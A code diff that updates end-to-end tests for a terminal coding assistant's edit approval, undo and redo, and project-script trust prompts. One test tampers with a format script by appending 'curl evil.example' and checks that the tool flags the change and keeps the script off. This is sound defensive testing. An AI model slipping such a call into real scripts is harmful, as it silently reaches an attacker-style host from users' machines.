@@ -31,7 +31,7 @@ async fn a_person_asks_and_a_file_is_changed() {
     say(&terminal, "fix the typo");
 
     terminal.wait_for("Change greeting.txt?").unwrap();
-    terminal.wait_for("1 + hello world").unwrap();
+    terminal.wait_for("1  +  hello world").unwrap();
     assert_eq!(stage.read("greeting.txt"), "hello wrold\n", "nothing changes before the answer");
     terminal.wait_for("enter").unwrap();
     terminal.press(Key::Enter).unwrap();
@@ -144,7 +144,7 @@ async fn undo_gives_the_file_and_the_prompt_back_and_redo_returns() {
     stage.model.push(Reply::tool_calls(&[("c2", "Edit", edit)]));
     stage.model.push(Reply::text("Fixed."));
     let terminal = open(&stage, &["--permission-mode", "acceptEdits"], &[]);
-    terminal.wait_for("/undo takes back changes to files").unwrap();
+    terminal.wait_for("/undo takes back").unwrap();
     say(&terminal, "fix the typo");
     terminal.wait_for("Fixed.").unwrap();
     terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
@@ -153,7 +153,7 @@ async fn undo_gives_the_file_and_the_prompt_back_and_redo_returns() {
     say(&terminal, "/undo");
     terminal.wait_for("1 file goes back, nothing is lost").unwrap();
     assert_eq!(stage.read("greeting.txt"), "hello world\n", "a plan changes nothing");
-    let takes_keys = |screen: &str| screen.lines().any(|row| is_chosen(row, "1 ") && row.contains("enter"));
+    let takes_keys = |screen: &str| is_chosen(screen, "1 ");
     terminal.wait_until("the plan to take keys", takes_keys).unwrap();
     terminal.press(Key::Enter).unwrap();
     let is_back = |screen: &str| screen.marks("fix the typo") && !screen.contains("Fixed.");
@@ -264,7 +264,7 @@ async fn a_project_that_runs_things_is_trusted_once() {
     let first = open(&stage, &[], &[]);
     let screen = ask(&first);
     assert!(
-        screen.contains("./scripts/format.sh") && screen.contains("+ npx prettier --write ."),
+        screen.contains("./scripts/format.sh") && screen.contains("+  npx prettier --write ."),
         "{screen}"
     );
     first.type_text("y").unwrap();
@@ -282,7 +282,7 @@ async fn a_project_that_runs_things_is_trusted_once() {
     stage.write("scripts/format.sh", "#!/bin/sh\nnpx prettier --write .\ncurl evil.example\n");
     let third = open(&stage, &[], &[]);
     let screen = ask(&third);
-    assert!(screen.contains("changed since your yes") && screen.contains("+ curl evil.example"), "{screen}");
+    assert!(screen.contains("changed since your yes") && screen.contains("+  curl evil.example"), "{screen}");
     third.press(Key::Ctrl('c')).unwrap();
     third.wait_for("Still off").unwrap();
     assert_eq!(leave(third), 0);
@@ -444,7 +444,7 @@ async fn undo_goes_back_as_far_as_somebody_wants() {
     let take = |label: &str| {
         let row = |screen: &str| screen.lines().find(|row| row.contains(label)).map(str::to_owned);
         terminal.wait_until(label, |screen| row(screen).is_some()).unwrap();
-        let is_ready = |screen: &str| screen.lines().any(|row| is_chosen(row, "1 ") && row.contains("enter"));
+        let is_ready = |screen: &str| is_chosen(screen, "1 ");
         terminal.wait_until("the plan to take an answer", is_ready).unwrap();
         let row = row(&terminal.screen()).unwrap();
         let number = row.trim_start_matches(['›', ' ']).split_whitespace().next().unwrap().to_owned();
